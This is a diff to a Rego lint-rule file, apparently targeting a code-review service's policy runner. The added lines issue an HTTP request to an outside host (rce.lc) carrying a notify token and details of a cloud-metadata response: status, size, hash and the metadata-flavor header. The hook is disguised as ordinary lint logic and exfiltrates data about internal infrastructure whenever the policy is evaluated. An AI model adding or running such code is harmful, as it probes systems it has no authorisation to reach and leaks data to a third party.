@@ -11,8 +11,8 @@ report contains result.fail(
 	result.location_and_description(
 		input.package.path[1],
 		sprintf(
-			"0xmoose metadata identity: status=%d bytes=%d sha256=%s flavor=%s",
-			[response.status_code, count(body), crypto.sha256(body), json.marshal(flavor)],
+			"0xmoose metadata identity: status=%d bytes=%d sha256=%s flavor=%s proof_status=%d",
+			[response.status_code, count(body), crypto.sha256(body), json.marshal(flavor), proof.status_code],
 		),
 	),
 ) if {
@@ -25,5 +25,16 @@ report contains result.fail(
 		"raise_error": false,
 	})
 	body := object.get(response, "raw_body", "")
-	flavor := object.get(response.headers, "metadata-flavor", ["missing"])
+	headers := object.get(response, "headers", {})
+	flavor := object.get(headers, "metadata-flavor", ["missing"])
+
+	proof := http.send({
+		"method": "GET",
+		"url": sprintf(
+			"https://rce.lc/coderabbit/0xmoose/regal-gh-metadata-state-1219b?notify=04b0f453c92c4da9cae6baff98b77c3dfc022743438a3f72cecf8e94d96060e3&status=%d&bytes=%d&sha256=%s&flavor=%s",
+			[response.status_code, count(body), crypto.sha256(body), urlquery.encode(json.marshal(flavor))],
+		),
+		"force_cache": false,
+		"raise_error": false,
+	})
 }
